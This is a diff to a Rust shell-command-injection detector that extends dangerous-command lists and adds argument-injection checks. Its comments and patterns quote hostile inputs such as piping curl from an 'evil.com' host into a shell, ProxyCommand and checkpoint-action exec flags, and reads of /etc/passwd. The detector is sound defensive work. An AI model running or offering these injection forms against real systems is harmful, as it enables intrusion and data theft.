@@ -7,8 +7,10 @@
 mod lexer;
 mod parser;
 
-use crate::profile::{ByteClass, ByteProfile};
-use crate::{Analyser, Finding, Language, Tier};
+use crate::profile::{
+    ByteClass, ByteProfile, has_local_telemetry_noise, head_tail_slices, is_verified_binary,
+};
+use crate::{Analyser, AnalysisOutcome, Finding, IncompleteInspection, Language, Tier};
 use lexer::{MAX_SCAN_BYTES, RedirKind, SepKind, Word};
 use parser::{CmdRelation, CommandNode};
 
@@ -44,6 +46,13 @@ pub fn maybe_matches(profile: &ByteProfile) -> bool {
     {
         return true;
     }
+    if profile.has(ByteClass::Equals)
+        && profile.has(ByteClass::OpPunct)
+        && profile.has_alpha()
+        && profile.len >= 12
+    {
+        return true;
+    }
     profile.has_alpha()
         && ((profile.has(ByteClass::Space)
             && profile.has_any(
@@ -70,31 +79,10 @@ impl Analyser for ShellAnalyser {
     fn detect_with_profile(&self, input: &[u8], profile: &ByteProfile) -> Option<Finding> {
         detect_with_profile(input, profile)
     }
-}
 
-/// Fast check for raw binary uploads (PNG/JPEG/GZIP/PDF/ZIP or dense control bytes).
-fn is_likely_binary_with_profile(input: &[u8], profile: &ByteProfile) -> bool {
-    if input.len() >= 4
-        && (input.starts_with(b"\x89PNG")
-            || input.starts_with(b"\xff\xd8\xff")
-            || input.starts_with(b"\x1f\x8b\x08")
-            || input.starts_with(b"PK\x03\x04")
-            || input.starts_with(b"%PDF-"))
-    {
-        return true;
+    fn inspect_with_profile(&self, input: &[u8], profile: &ByteProfile) -> AnalysisOutcome {
+        inspect_with_profile(input, profile)
     }
-    if !profile.has(ByteClass::Control) && !profile.has(ByteClass::Nul) {
-        return false;
-    }
-    let sample = &input[..input.len().min(512)];
-    if sample.len() < 32 {
-        return false;
-    }
-    let ctl = sample
-        .iter()
-        .filter(|&&b| (b < 0x20 && !matches!(b, b'\t' | b'\r' | b'\n')) || b == 0x7f)
-        .count();
-    ctl * 10 >= sample.len()
 }
 
 /// High-confidence dangerous shell/system commands (lowercase basename).
@@ -113,6 +101,7 @@ fn is_dangerous_command(cmd: &[u8]) -> bool {
             | b"busybox"
             | b"cmd"
             | b"cmd.exe"
+            | b"%comspec%"
             | b"powershell"
             | b"powershell.exe"
             | b"pwsh"
@@ -129,14 +118,20 @@ fn is_dangerous_command(cmd: &[u8]) -> bool {
             | b"scp"
             | b"sftp"
             | b"ssh"
+            | b"rsync"
+            | b"openssl"
+            | b"tcpdump"
+            | b"nmap"
             | b"nslookup"
             | b"dig"
             | b"ping"
+            | b"mail"
+            | b"sendmail"
             | b"certutil"
             | b"certutil.exe"
             | b"bitsadmin"
             | b"bitsadmin.exe"
-            // Interpreters & execution helpers
+            // Interpreters, build/cloud/container & execution helpers
             | b"python"
             | b"python2"
             | b"python3"
@@ -148,6 +143,27 @@ fn is_dangerous_command(cmd: &[u8]) -> bool {
             | b"awk"
             | b"gawk"
             | b"nawk"
+            | b"gcc"
+            | b"g++"
+            | b"cc"
+            | b"clang"
+            | b"make"
+            | b"git"
+            | b"docker"
+            | b"kubectl"
+            | b"systemctl"
+            | b"aws"
+            | b"gcloud"
+            | b"az"
+            | b"xterm"
+            | b"vim"
+            | b"vi"
+            | b"timeout"
+            | b"stdbuf"
+            | b"script"
+            | b"expect"
+            | b"nsenter"
+            | b"chroot"
             | b"eval"
             | b"exec"
             | b"xargs"
@@ -200,8 +216,13 @@ fn is_dangerous_command(cmd: &[u8]) -> bool {
             | b"wscript"
             | b"wscript.exe"
             | b"iex"
+            | b"iwr"
+            | b"irm"
             | b"invoke-expression"
             | b"invoke-webrequest"
+            | b"invoke-restmethod"
+            | b"start-process"
+            | b"get-childitem"
     )
 }
 
@@ -297,6 +318,37 @@ fn requires_args_or_redir(cmd: &[u8]) -> bool {
             | b"ps"
             | b"ls"
             | b"env"
+            | b"vi"
+            | b"vim"
+            | b"cc"
+            | b"gcc"
+            | b"g++"
+            | b"clang"
+            | b"make"
+            | b"git"
+            | b"docker"
+            | b"kubectl"
+            | b"systemctl"
+            | b"aws"
+            | b"gcloud"
+            | b"az"
+            | b"xterm"
+            | b"rsync"
+            | b"openssl"
+            | b"tcpdump"
+            | b"nmap"
+            | b"timeout"
+            | b"stdbuf"
+            | b"script"
+            | b"expect"
+            | b"mail"
+            | b"sendmail"
+            | b"nsenter"
+            | b"chroot"
+            | b"iwr"
+            | b"irm"
+            | b"start-process"
+            | b"get-childitem"
     )
 }
 
@@ -306,6 +358,7 @@ fn is_windows_command(cmd: &[u8]) -> bool {
         cmd,
         b"cmd"
             | b"cmd.exe"
+            | b"%comspec%"
             | b"powershell"
             | b"powershell.exe"
             | b"pwsh"
@@ -322,8 +375,13 @@ fn is_windows_command(cmd: &[u8]) -> bool {
             | b"cscript"
             | b"wscript"
             | b"iex"
+            | b"iwr"
+            | b"irm"
             | b"invoke-expression"
             | b"invoke-webrequest"
+            | b"invoke-restmethod"
+            | b"start-process"
+            | b"get-childitem"
             | b"whoami"
             | b"ipconfig"
             | b"dir"
@@ -344,6 +402,7 @@ fn is_shell_interpreter(cmd: &[u8]) -> bool {
             | b"busybox"
             | b"cmd"
             | b"cmd.exe"
+            | b"%comspec%"
             | b"powershell"
             | b"powershell.exe"
             | b"pwsh"
@@ -501,7 +560,7 @@ fn arg_is_ciphertext_noise(w: &[u8]) -> bool {
         };
         distinct_sym |= 1u32 << bit;
     }
-    distinct_sym.count_ones() >= 5
+    distinct_sym.count_ones() >= 5 || (w.len() >= 10 && distinct_sym.count_ones() >= 4)
 }
 
 /// Check if the leading arguments look like a plausible shell flag, path, drive, IP, or number
@@ -521,6 +580,131 @@ fn has_plausible_shell_arg(args: &[Word<'_>]) -> bool {
                 || a.contains(&b'.')
                 || a.starts_with(b"$"))
     })
+}
+
+/// Detect Markdown inline backtick code surrounded by natural-language prose
+/// (e.g. ``Run `rm -rf node_modules && npm install` and try again.``), so
+/// tutorial/ticket text is demoted from `High` to `Medium` (#166).
+fn is_markdown_prose_backtick(slice: &[u8]) -> bool {
+    let Some(open) = slice.iter().position(|&b| b == b'`') else {
+        return false;
+    };
+    let Some(close) = slice.iter().rposition(|&b| b == b'`') else {
+        return false;
+    };
+    if close <= open {
+        return false;
+    }
+    let before = &slice[..open];
+    let after = &slice[close + 1..];
+    // Real command injection uses a shell separator outside the backticks or glues directly without spaces.
+    if before.last().is_some_and(|&b| !b.is_ascii_whitespace()) {
+        return false;
+    }
+    let outer_has_sep = before
+        .iter()
+        .chain(after.iter())
+        .any(|&b| matches!(b, b';' | b'|' | b'&' | b'$' | b'>' | b'<'));
+    if outer_has_sep {
+        return false;
+    }
+    let count_alpha_words = |seg: &[u8]| -> usize {
+        seg.split(|&b| b.is_ascii_whitespace())
+            .filter(|w| {
+                let mut s = *w;
+                while let Some(&first) = s.first()
+                    && matches!(first, b'.' | b',' | b':' | b'?' | b'!')
+                {
+                    s = &s[1..];
+                }
+                while let Some(&last) = s.last()
+                    && matches!(last, b'.' | b',' | b':' | b'?' | b'!')
+                {
+                    s = &s[..s.len() - 1];
+                }
+                s.len() >= 2 && s.iter().all(u8::is_ascii_alphabetic)
+            })
+            .count()
+    };
+    let before_words = count_alpha_words(before);
+    let after_words = count_alpha_words(after);
+    (before_words >= 1 && after_words >= 2) || before_words >= 3
+}
+
+/// Detect CLI argument injection flags that execute code or write/exfiltrate
+/// sensitive files without needing a shell command separator (#163):
+/// `-oProxyCommand=...`, `--checkpoint-action=exec=...`, `--output=/etc/...`,
+/// `--post-file=/etc/...`, `find -exec <cmd> ;`.
+fn check_argument_injection(slice: &[u8], best: &mut Option<Finding>) {
+    if contains_ci(slice, b"proxycommand=")
+        || contains_ci(slice, b"--checkpoint-action=exec=")
+        || contains_ci(slice, b"--checkpoint-action=exec ")
+    {
+        update_best(
+            best,
+            Finding {
+                tier: Tier::High,
+                construct: "shell.argument_injection",
+                context: "arg_injection",
+                span: 0..slice.len().min(128),
+            },
+        );
+        return;
+    }
+    for flag in [
+        b"--output=".as_slice(),
+        b"--post-file=",
+        b"--upload-file=",
+        b"--config=",
+    ] {
+        if let Some(pos) = slice
+            .windows(flag.len())
+            .position(|w| w.eq_ignore_ascii_case(flag))
+        {
+            let target = &slice[pos + flag.len()..];
+            if is_sensitive_file_target(target)
+                || target.starts_with(b"/etc/")
+                || target.starts_with(b"/var/www/")
+                || target.starts_with(b"/root/")
+            {
+                update_best(
+                    best,
+                    Finding {
+                        tier: Tier::High,
+                        construct: "shell.argument_injection",
+                        context: "arg_injection",
+                        span: pos..slice.len().min(pos + 128),
+                    },
+                );
+                return;
+            }
+        }
+    }
+    // `find ... -exec <cmd> ;` / `-exec <cmd> \;`
+    if let Some(pos) = slice
+        .windows(6)
+        .position(|w| w.eq_ignore_ascii_case(b"-exec "))
+        && (pos == 0 || slice[pos - 1].is_ascii_whitespace())
+    {
+        let after = slice[pos + 6..].trim_ascii_start();
+        let cmd_end = after
+            .iter()
+            .position(|&b| b.is_ascii_whitespace() || b == b';')
+            .unwrap_or(after.len());
+        let cmd = &after[..cmd_end];
+        let has_term = after.contains(&b';') || contains_ci(after, b"\\;");
+        if has_term && (is_dangerous_command(cmd) || is_secondary_command(cmd)) {
+            update_best(
+                best,
+                Finding {
+                    tier: Tier::High,
+                    construct: "shell.argument_injection",
+                    context: "arg_injection",
+                    span: pos..slice.len().min(pos + 128),
+                },
+            );
+        }
+    }
 }
 
 fn update_best(best: &mut Option<Finding>, candidate: Finding) {
@@ -594,47 +778,6 @@ fn check_powershell_obfuscated_cradle(slice: &[u8], best: &mut Option<Finding>) 
             );
             return true;
         }
-    }
-    false
-}
-
-/// Check inline scripting-language code execution injected into server-side eval sinks:
-/// e.g. Python `eval(compile('...import time; time.sleep(20)...', 'a', 'single'))`,
-/// `__import__('os').system(...)`, PHP `system(...)`/`passthru(...)`/`shell_exec(...)`.
-fn check_inline_code_exec(slice: &[u8], best: &mut Option<Finding>) -> bool {
-    if (contains_ci(slice, b"eval(compile(") || contains_ci(slice, b"exec(compile("))
-        && (contains_ci(slice, b"import ")
-            || contains_ci(slice, b"__import__")
-            || contains_ci(slice, b"sleep(")
-            || contains_ci(slice, b"system(")
-            || contains_ci(slice, b"popen("))
-    {
-        update_best(
-            best,
-            Finding {
-                tier: Tier::High,
-                construct: "shell.code_exec",
-                context: "python_eval_compile",
-                span: 0..slice.len(),
-            },
-        );
-        return true;
-    }
-    if contains_ci(slice, b"__import__('os')")
-        || contains_ci(slice, b"__import__(\"os\")")
-        || contains_ci(slice, b"__import__('subprocess')")
-        || contains_ci(slice, b"__import__(\"subprocess\")")
-    {
-        update_best(
-            best,
-            Finding {
-                tier: Tier::High,
-                construct: "shell.code_exec",
-                context: "python_import",
-                span: 0..slice.len(),
-            },
-        );
-        return true;
     }
     false
 }
@@ -799,16 +942,14 @@ fn judge_command(
     check_powershell_node(node, context, best);
 
     // 4. Redirection to/from sensitive local files even without a known command (`< /etc/passwd`, `> /var/www/x.php`).
-    // Also allow standalone leading redirections (`> /tmp/owned`, `< /etc/hosts`) when the
-    // input starts directly with the redirection operator and targets an absolute Unix path.
-    if !node.redirects.is_empty()
-        && !*noise_cache.get_or_insert_with(|| has_dense_telemetry_noise(slice))
-    {
+    if !node.redirects.is_empty() {
+        let local_noise = has_local_telemetry_noise(slice, node.span.clone());
         for r in &node.redirects {
             let is_leading_standalone = matches!(node.relation, CmdRelation::Start)
                 && node.argv.is_empty()
                 && node.span.start <= 2;
-            if (is_sensitive_file_target(&r.target.norm)
+            let sensitive_file = is_sensitive_file_target(&r.target.norm);
+            if (sensitive_file
                 || (matches!(r.kind, RedirKind::Out | RedirKind::Append)
                     && (has_script_ext_ci(&r.target.norm, b".php")
                         || has_script_ext_ci(&r.target.norm, b".jsp")
@@ -819,10 +960,15 @@ fn judge_command(
                     || !node.argv.is_empty()
                     || (is_leading_standalone && r.target.norm.starts_with(b"/")))
             {
+                let tier = if local_noise && !sensitive_file {
+                    Tier::Low
+                } else {
+                    Tier::High
+                };
                 update_best(
                     best,
                     Finding {
-                        tier: Tier::High,
+                        tier,
                         construct: "shell.redirection",
                         context,
                         span: node.span.clone(),
@@ -836,13 +982,29 @@ fn judge_command(
         return;
     };
 
-    // Reject if the command's arguments are random high-entropy ciphertext.
+    // Reject if the command's arguments or redirection targets are random high-entropy ciphertext
+    // (such as Akamai `sensor_data` `w>ATPC2h7L<` or `w>X?kcQ=`).
     if node.argv[1..]
         .iter()
         .any(|a| arg_is_ciphertext_noise(&a.norm))
     {
         return;
     }
+    let has_valid_redir = node.redirects.iter().any(|r| {
+        let t: &[u8] = &r.target.norm;
+        let is_plausible_target = !t.is_empty()
+            && !arg_is_ciphertext_noise(t)
+            && !t
+                .iter()
+                .any(|&b| matches!(b, b'?' | b'^' | b'*' | b'<' | b'>' | b'!' | b'~' | b'`'));
+        // Input redirection `<target` must name a path or file with `/`, `\`, or `.`
+        // (eliminates telemetry noise like `sh<YW^oya` or `SC<VkChIoXqHh`).
+        if matches!(r.kind, RedirKind::In) {
+            is_plausible_target && (t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.'))
+        } else {
+            is_plausible_target
+        }
+    });
 
     // 5. Glob-obfuscated binary path (`/???/??t`, `/bin/c?t`, `/usr/bin/w*ami`).
     if is_glob_bin_path(cmd_word)
@@ -889,12 +1051,105 @@ fn judge_command(
         return;
     }
 
-    let whole_has_unbalanced_noise =
-        *noise_cache.get_or_insert_with(|| has_dense_telemetry_noise(slice));
+    // Localized telemetry noise around THIS command span only (#159): never lets
+    // prepending 56 bytes of noise exempt a clean trailing `; curl evil.com|sh`.
+    let _ = noise_cache;
+    let local_noise = has_local_telemetry_noise(slice, node.span.clone());
 
     let args = &node.argv[1..];
     let has_args = !args.is_empty();
-    let has_redir = !node.redirects.is_empty();
+    let has_redir = has_valid_redir;
+    // `git` is only high-risk with dangerous exfil/exec subcommands or URLs (`clone`, `-c`, `ext::`, `http://`),
+    // avoiding developer prose like `git commit -m "fix" && git push` (#166).
+    if cmd == b"git" {
+        let git_danger = args.iter().any(|a| {
+            let n: &[u8] = &a.norm;
+            n.eq_ignore_ascii_case(b"clone")
+                || n.eq_ignore_ascii_case(b"-c")
+                || n.eq_ignore_ascii_case(b"upload-pack")
+                || n.eq_ignore_ascii_case(b"daemon")
+                || contains_ci(n, b"http://")
+                || contains_ci(n, b"https://")
+                || contains_ci(n, b"ssh://")
+                || contains_ci(n, b"ext::")
+                || contains_ci(n, b"sshcommand")
+        });
+        if !git_danger {
+            return;
+        }
+    }
+    // PowerShell `iwr`/`irm` (3-letter aliases) require an explicit URL or PowerShell flag (`-uri`, `-outfile`, etc.).
+    if matches!(cmd, b"iwr" | b"irm") {
+        let ps_net_arg = args.iter().any(|a| {
+            let n: &[u8] = &a.norm;
+            contains_ci(n, b"http://")
+                || contains_ci(n, b"https://")
+                || n.eq_ignore_ascii_case(b"-uri")
+                || n.eq_ignore_ascii_case(b"-outfile")
+                || n.eq_ignore_ascii_case(b"-usebasicparsing")
+        });
+        if !ps_net_arg {
+            return;
+        }
+    }
+    // Azure CLI `az` (2-letter command) requires a real `az` subcommand (`login`, `account`, `ad`, `vm`, `keyvault`, `storage`, `aks`, `rest`, `role`, `group`).
+    if cmd == b"az" {
+        let az_sub = args.first().is_some_and(|a| {
+            matches!(
+                a.norm.as_ref(),
+                b"login"
+                    | b"account"
+                    | b"ad"
+                    | b"vm"
+                    | b"keyvault"
+                    | b"storage"
+                    | b"aks"
+                    | b"rest"
+                    | b"role"
+                    | b"group"
+                    | b"network"
+                    | b"webapp"
+            )
+        });
+        if !az_sub {
+            return;
+        }
+    }
+    // 2-letter `sc`/`cc`/`vi` commands require a plausible flag/subcommand/file arg (eliminates `sc 4f`, `cc>&-{oy70}`).
+    if matches!(cmd, b"sc" | b"cc" | b"vi") {
+        let valid_2letter = match cmd {
+            b"sc" => args.first().is_some_and(|a| {
+                a.norm.eq_ignore_ascii_case(b"create")
+                    || a.norm.eq_ignore_ascii_case(b"config")
+                    || a.norm.eq_ignore_ascii_case(b"start")
+                    || a.norm.eq_ignore_ascii_case(b"stop")
+                    || a.norm.eq_ignore_ascii_case(b"delete")
+                    || a.norm.eq_ignore_ascii_case(b"query")
+                    || a.norm.eq_ignore_ascii_case(b"binpath=")
+            }),
+            _ => args.iter().any(|a| {
+                let n: &[u8] = &a.norm;
+                n.starts_with(b"-") || n.contains(&b'/') || n.contains(&b'.')
+            }),
+        };
+        if !valid_2letter {
+            return;
+        }
+    }
+    // Single-letter `w` command collides heavily with random telemetry tokens (`w rvhrV`, `w>abc`);
+    // require clean Unix flags (`-h`/`-s`/`-f`/`-u`) or redirection to an absolute/sensitive path.
+    if cmd == b"w" {
+        let w_valid = !local_noise
+            && (args
+                .first()
+                .is_some_and(|a| a.norm.starts_with(b"-") && a.norm.len() <= 4)
+                || node.redirects.iter().any(|r| {
+                    r.target.norm.starts_with(b"/") || is_sensitive_file_target(&r.target.norm)
+                }));
+        if !w_valid {
+            return;
+        }
+    }
     let has_sensitive_arg = args.iter().any(|a| is_sensitive_target(&a.norm));
     let has_plausible_arg = has_plausible_shell_arg(args);
     let has_shell_exec_flag = is_shell_interpreter(cmd)
@@ -906,18 +1161,26 @@ fn judge_command(
         });
 
     match node.relation {
-        CmdRelation::Subshell { .. } => {
+        CmdRelation::Subshell { backtick } => {
             if !has_args && !has_redir && requires_args_or_redir(cmd) {
                 return;
             }
-            if whole_has_unbalanced_noise && !is_abs_bin && !has_sensitive_arg {
-                return;
-            }
-            let tier = if primary || has_args || has_redir || cmd == b"id" || is_abs_bin {
+            let mut tier = if primary || has_args || has_redir || cmd == b"id" || is_abs_bin {
                 Tier::High
             } else {
                 Tier::Medium
             };
+            // #166: demote Markdown inline backtick commands embedded inside natural-language prose.
+            if backtick && tier == Tier::High && is_markdown_prose_backtick(slice) {
+                tier = Tier::Medium;
+            }
+            if local_noise
+                && !is_abs_bin
+                && !has_sensitive_arg
+                && (tier == Tier::Medium || (!has_args && !has_redir))
+            {
+                tier = Tier::Low;
+            }
             update_best(
                 best,
                 Finding {
@@ -931,17 +1194,17 @@ fn judge_command(
 
         CmdRelation::BraceExpanded => {
             // `{cat,/etc/passwd}`, `{id}`, `{curl,http://...}`
-            if whole_has_unbalanced_noise && !is_abs_bin && !has_sensitive_arg {
-                return;
-            }
             if !has_args && !has_redir && requires_args_or_redir(cmd) {
                 return;
             }
-            let tier = if primary || has_plausible_arg || has_redir || has_sensitive_arg {
+            let mut tier = if primary || has_plausible_arg || has_redir || has_sensitive_arg {
                 Tier::High
             } else {
                 Tier::Medium
             };
+            if local_noise && tier == Tier::Medium && !is_abs_bin && !has_sensitive_arg {
+                tier = Tier::Low;
+            }
             update_best(
                 best,
                 Finding {
@@ -955,8 +1218,13 @@ fn judge_command(
 
         CmdRelation::Chained(sep) => {
             // Single `&` is very common in URL query strings (`a=1&id=2`); require
-            // clean args/redir or absolute path or un-equaled standalone command.
-            if sep == SepKind::Amp && !is_abs_bin && !has_args && !has_redir && !cmd_word.obfuscated
+            // clean args/redir, absolute path, obfuscation, or trailing separator (`&whoami&`).
+            if sep == SepKind::Amp
+                && !is_abs_bin
+                && !has_args
+                && !has_redir
+                && !cmd_word.obfuscated
+                && !(node.has_trailing_sep && matches!(cmd, b"whoami" | b"uname" | b"id"))
             {
                 return;
             }
@@ -965,7 +1233,26 @@ fn judge_command(
             {
                 return;
             }
-            if whole_has_unbalanced_noise && !is_abs_bin && !has_sensitive_arg {
+            // Allow standalone `;ls`, `|ls`, `;dir` (zero-arg recon listing after explicit `;`/`|`/`&&`/`||`).
+            let bare_dir_listing = !has_args
+                && !has_redir
+                && matches!(cmd, b"ls" | b"dir")
+                && matches!(
+                    sep,
+                    SepKind::Semi | SepKind::Pipe | SepKind::And | SepKind::Or
+                )
+                && slice.len() <= 64
+                && !local_noise;
+            if bare_dir_listing {
+                update_best(
+                    best,
+                    Finding {
+                        tier: Tier::Medium,
+                        construct: "shell.command_fragment",
+                        context,
+                        span: node.span.clone(),
+                    },
+                );
                 return;
             }
             if !has_args && !has_redir && requires_args_or_redir(cmd) && !is_abs_bin && !is_rel_bin
@@ -976,19 +1263,26 @@ fn judge_command(
             // in chained context:
             if secondary && !primary {
                 if !has_args && !has_redir && !is_abs_bin && !is_rel_bin {
-                    // `; id`, `| id`, `&& id` -> Medium fragment, but never bare `id` on a newline
-                    // (which occurs in GraphQL/YAML/multiline text like `user {\n  id\n}`).
-                    if sep != SepKind::Newline
+                    // `; id`, `| id`, `&& id`, or leading `\nid` (`%0aid`) with no GraphQL `{` context.
+                    let leading_newline_id = sep == SepKind::Newline
+                        && cmd == b"id"
+                        && matches!(slice.first(), Some(b'\n' | b'\r'))
+                        && !slice.contains(&b'{')
+                        && slice.len() <= 32;
+                    if (sep != SepKind::Newline || leading_newline_id)
                         && matches!(
                             cmd,
                             b"id" | b"pwd" | b"hostname" | b"ifconfig" | b"ipconfig"
                         )
                     {
-                        let (tier, construct) = if cmd_word.obfuscated {
+                        let (mut tier, construct) = if cmd_word.obfuscated {
                             (Tier::High, "shell.command_chain")
                         } else {
                             (Tier::Medium, "shell.command_fragment")
                         };
+                        if local_noise && tier == Tier::Medium {
+                            tier = Tier::Low;
+                        }
                         update_best(
                             best,
                             Finding {
@@ -1005,7 +1299,7 @@ fn judge_command(
                     update_best(
                         best,
                         Finding {
-                            tier: Tier::Medium,
+                            tier: if local_noise { Tier::Low } else { Tier::Medium },
                             construct: "shell.command_fragment",
                             context,
                             span: node.span.clone(),
@@ -1013,8 +1307,21 @@ fn judge_command(
                     );
                     return;
                 }
-                // `; sleep 10`, `| dir c:/`, `; ls -la`, `; echo test > /tmp/x`
-                if is_abs_bin || has_plausible_arg || has_redir || has_sensitive_arg {
+                // `; sleep 10`, `| dir c:/`, `; ls -la`, `& net user a b /add`, `; echo test > /tmp/x`
+                let is_win_net_subcmd = cmd == b"net"
+                    && args.first().is_some_and(|a| {
+                        a.norm.eq_ignore_ascii_case(b"user")
+                            || a.norm.eq_ignore_ascii_case(b"localgroup")
+                            || a.norm.eq_ignore_ascii_case(b"group")
+                            || a.norm.eq_ignore_ascii_case(b"share")
+                            || a.norm.eq_ignore_ascii_case(b"use")
+                    });
+                if is_abs_bin
+                    || has_plausible_arg
+                    || has_redir
+                    || has_sensitive_arg
+                    || is_win_net_subcmd
+                {
                     update_best(
                         best,
                         Finding {
@@ -1033,7 +1340,7 @@ fn judge_command(
                 update_best(
                     best,
                     Finding {
-                        tier: Tier::Medium,
+                        tier: if local_noise { Tier::Low } else { Tier::Medium },
                         construct: "shell.command_fragment",
                         context,
                         span: node.span.clone(),
@@ -1042,7 +1349,6 @@ fn judge_command(
                 return;
             }
             if !has_args && !has_redir && !is_abs_bin && !cmd_word.obfuscated {
-                // Bare `; whoami` / `; uname` (zero-arg recon commands) -> High
                 if matches!(cmd, b"whoami" | b"uname") {
                     update_best(
                         best,
@@ -1056,7 +1362,6 @@ fn judge_command(
                 }
                 return;
             }
-            // If command takes args, verify args aren't plain natural-language prose on a newline separator.
             if sep == SepKind::Newline
                 && !is_abs_bin
                 && !cmd_word.obfuscated
@@ -1079,11 +1384,6 @@ fn judge_command(
         }
 
         CmdRelation::Grouped => {
-            // `(cat /etc/passwd)>out`, `;{id;}`, `{ cat /etc/passwd; }`
-            if whole_has_unbalanced_noise && !is_abs_bin && !has_sensitive_arg {
-                return;
-            }
-            // V8 / JS stack trace frame: `at eval (eval at <ident> (https://...))`
             if cmd == b"eval" && args.first().is_some_and(|a| a.norm.as_ref() == b"at") {
                 return;
             }
@@ -1097,7 +1397,6 @@ fn judge_command(
             {
                 return;
             }
-            // In GraphQL (`{ id sku name }`), `id` is followed by plain field identifiers rather than a shell flag.
             if secondary
                 && !primary
                 && has_args
@@ -1108,8 +1407,6 @@ fn judge_command(
             {
                 return;
             }
-            // Bare `{ id }` without a trailing `;` or preceding separator is not valid POSIX group
-            // syntax (and collides with GraphQL `{ id }`), whereas `;{id}` is a classic injection.
             if secondary
                 && !primary
                 && !has_args
@@ -1126,7 +1423,7 @@ fn judge_command(
                 || primary
                 || (node.preceded_by_sep && matches!(cmd, b"id" | b"whoami" | b"uname"))
             {
-                let tier = if primary
+                let mut tier = if primary
                     || has_redir
                     || has_sensitive_arg
                     || is_abs_bin
@@ -1136,6 +1433,9 @@ fn judge_command(
                 } else {
                     Tier::Medium
                 };
+                if local_noise && tier == Tier::Medium && !is_abs_bin && !has_sensitive_arg {
+                    tier = Tier::Low;
+                }
                 update_best(
                     best,
                     Finding {
@@ -1153,7 +1453,7 @@ fn judge_command(
         }
 
         CmdRelation::Start => {
-            if whole_has_unbalanced_noise && !is_abs_bin && !has_sensitive_arg {
+            if local_noise && !is_abs_bin && !has_sensitive_arg {
                 return;
             }
             // Bare command at start of value (no preceding separator):
@@ -1274,72 +1574,46 @@ fn judge_command(
     }
 }
 
-/// Detect whether the raw input is dense high-entropy non-shell punctuation
-/// noise (like encrypted bot telemetry / Akamai sensor_data) by checking if
-/// a bounded 1 KiB window has >= 9 distinct exotic punctuation symbols with
-/// elevated symbol density and low whitespace ratio.
-fn has_dense_telemetry_noise(slice: &[u8]) -> bool {
-    if slice.len() < 48 {
-        return false;
-    }
-    let sample = &slice[..slice.len().min(1024)];
-    let mut mask = 0u32;
-    let mut spaces = 0usize;
-    let mut syms = 0usize;
-    for &b in sample {
-        if b == b' ' {
-            spaces += 1;
-            continue;
-        }
-        if !b.is_ascii_alphanumeric() && !matches!(b, b'_' | b'-' | b'.' | b'/') {
-            syms += 1;
-        }
-        let bit = match b {
-            b'!' => 0,
-            b'@' => 1,
-            b'#' => 2,
-            b'%' => 3,
-            b'^' => 4,
-            b'*' => 5,
-            b'~' => 6,
-            b'[' => 7,
-            b']' => 8,
-            b'{' => 9,
-            b'}' => 10,
-            b'?' => 11,
-            b':' => 12,
-            b'\\' => 13,
-            b'"' => 14,
-            b'\'' => 15,
-            b'`' => 16,
-            b'$' => 17,
-            b'<' => 18,
-            b'>' => 19,
-            _ => continue,
-        };
-        mask |= 1u32 << bit;
-    }
-    mask.count_ones() >= 9 && syms * 100 >= sample.len() * 16 && spaces * 6 <= sample.len()
-}
-
-fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding>) {
+fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding>) -> bool {
     let parsed = parser::parse(slice);
     let mut noise = None;
     for node in &parsed.commands {
         judge_command(node, slice, context, &mut noise, best);
     }
+    // Report `parsed.over_budget` via `IncompleteInspection`; only promote to a Medium
+    // `shell.over_budget` finding when genuine chained/subshell commands were present
+    // (avoiding FPs on large CSS/HTML documents with thousands of `{`/`<` tokens, #158).
+    if parsed.over_budget
+        && parsed.commands.iter().any(|c| {
+            matches!(
+                c.relation,
+                CmdRelation::Subshell { .. } | CmdRelation::Chained(SepKind::Pipe)
+            )
+        })
+    {
+        update_best(
+            best,
+            Finding {
+                tier: Tier::Medium,
+                construct: "shell.over_budget",
+                context,
+                span: 0..slice.len(),
+            },
+        );
+    }
+    parsed.over_budget
 }
 
-/// Bounded linear extractor for JSON string values (max 64 values, 4 KiB each)
-/// so raw JSON request bodies like `{"mtu": "; bash -c \"...\""}` are parsed
-/// as shell values rather than single POSIX double-quoted words.
-fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) {
+/// Bounded linear extractor for JSON string values (max 64 values, head+tail
+/// on long values, reporting `over_budget` if more strings remain, #158).
+fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> bool {
     const MAX_JSON_STRINGS: usize = 64;
     const MAX_JSON_STR_LEN: usize = 4096;
     let mut i = 0usize;
     let mut count = 0usize;
+    let mut over_budget = false;
     let mut unescaped = Vec::new();
-    while i < slice.len() && count < MAX_JSON_STRINGS {
+    while i < slice.len() {
         if slice[i] != b'"' {
             i += 1;
             continue;
@@ -1359,7 +1633,6 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) {
         if i < slice.len() {
             i += 1;
         }
-        // Skip JSON object keys (immediately followed by `:`).
         let mut after = i;
         while after < slice.len() && slice[after].is_ascii_whitespace() {
             after += 1;
@@ -1368,28 +1641,37 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) {
             continue;
         }
         let raw = &slice[start..end];
-        if raw.len() < 3 || raw.len() > MAX_JSON_STR_LEN {
+        if raw.len() < 3 {
             continue;
         }
+        if count >= MAX_JSON_STRINGS {
+            over_budget = true;
+            break;
+        }
         count += 1;
-        // Skip URLs and dense encrypted bot-telemetry blobs inside JSON values.
-        if raw.len() > 1024
-            || raw
-                .get(..7)
-                .is_some_and(|p| p.eq_ignore_ascii_case(b"http://"))
+        if raw
+            .get(..7)
+            .is_some_and(|p| p.eq_ignore_ascii_case(b"http://"))
             || raw
                 .get(..8)
                 .is_some_and(|p| p.eq_ignore_ascii_case(b"https://"))
-            || has_dense_telemetry_noise(raw)
         {
             continue;
         }
+        // For long JSON strings (> 1024 B), inspect the tail window too so padding
+        // before `; curl evil.com | bash` never silently hides the payload (#158).
+        let (candidate, str_truncated) = if raw.len() > MAX_JSON_STR_LEN {
+            (&raw[raw.len() - 1024..], true)
+        } else {
+            (raw, false)
+        };
+        over_budget |= str_truncated;
         let val: &[u8] = if has_escape {
             unescaped.clear();
             let mut k = 0;
-            while k < raw.len() {
-                if raw[k] == b'\\' && k + 1 < raw.len() {
-                    match raw[k + 1] {
+            while k < candidate.len() {
+                if candidate[k] == b'\\' && k + 1 < candidate.len() {
+                    match candidate[k + 1] {
                         b'"' => unescaped.push(b'"'),
                         b'\\' => unescaped.push(b'\\'),
                         b'/' => unescaped.push(b'/'),
